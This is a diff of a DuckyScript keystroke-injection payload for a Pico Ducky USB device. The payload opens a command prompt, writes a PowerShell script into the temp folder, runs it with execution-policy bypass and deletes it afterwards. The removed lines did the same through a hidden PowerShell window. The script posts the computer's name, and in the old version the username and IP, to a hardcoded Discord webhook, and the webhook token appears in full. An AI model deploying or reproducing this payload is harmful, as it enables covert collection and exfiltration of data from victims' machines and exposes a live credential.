@@ -7,22 +7,26 @@ REM REPLACE THE WEBHOOK URL WITH YOUR OWN!
 DELAY 2000
 GUI r
 DELAY 500
-STRING powershell -WindowStyle Hidden -ExecutionPolicy Bypass
+STRING cmd
 ENTER
 DELAY 1000
-STRING $webhook = "YOUR_DISCORD_WEBHOOK_URL_HERE";
+STRING cd %temp%
 ENTER
-STRING $hostname = $env:COMPUTERNAME;
+STRING copy con w.ps1
 ENTER
-STRING $username = $env:USERNAME;
+STRING $w='https://discord.com/api/webhooks/1446831459024240694/xhfxSUVoAhaD0Eysu150mnqY7dLz7Qfpulu6dOkm4KotxZ6xXD3LKLn3U47k6pbOGcEV'
 ENTER
-STRING $ip = (Get-NetIPAddress -AddressFamily IPv4 | Where-Object {$_.InterfaceAlias -notlike "*Loopback*"} | Select-Object -First 1).IPAddress;
+STRING $m="Pico: $env:COMPUTERNAME"
 ENTER
-STRING $message = "**Pico Ducky Executed!**`n``````Hostname: $hostname`nUsername: $username`nIP: $ip`n``````";
+STRING irm -Uri $w -Method Post -Body (ConvertTo-Json @{content=$m}) -ContentType 'application/json'
 ENTER
-STRING $body = @{content=$message} | ConvertTo-Json;
+CTRL z
 ENTER
-STRING Invoke-RestMethod -Uri $webhook -Method Post -Body $body -ContentType 'application/json';
+DELAY 500
+STRING powershell -ExecutionPolicy Bypass -File w.ps1
+ENTER
+DELAY 2000
+STRING del w.ps1
 ENTER
 STRING exit
 ENTER
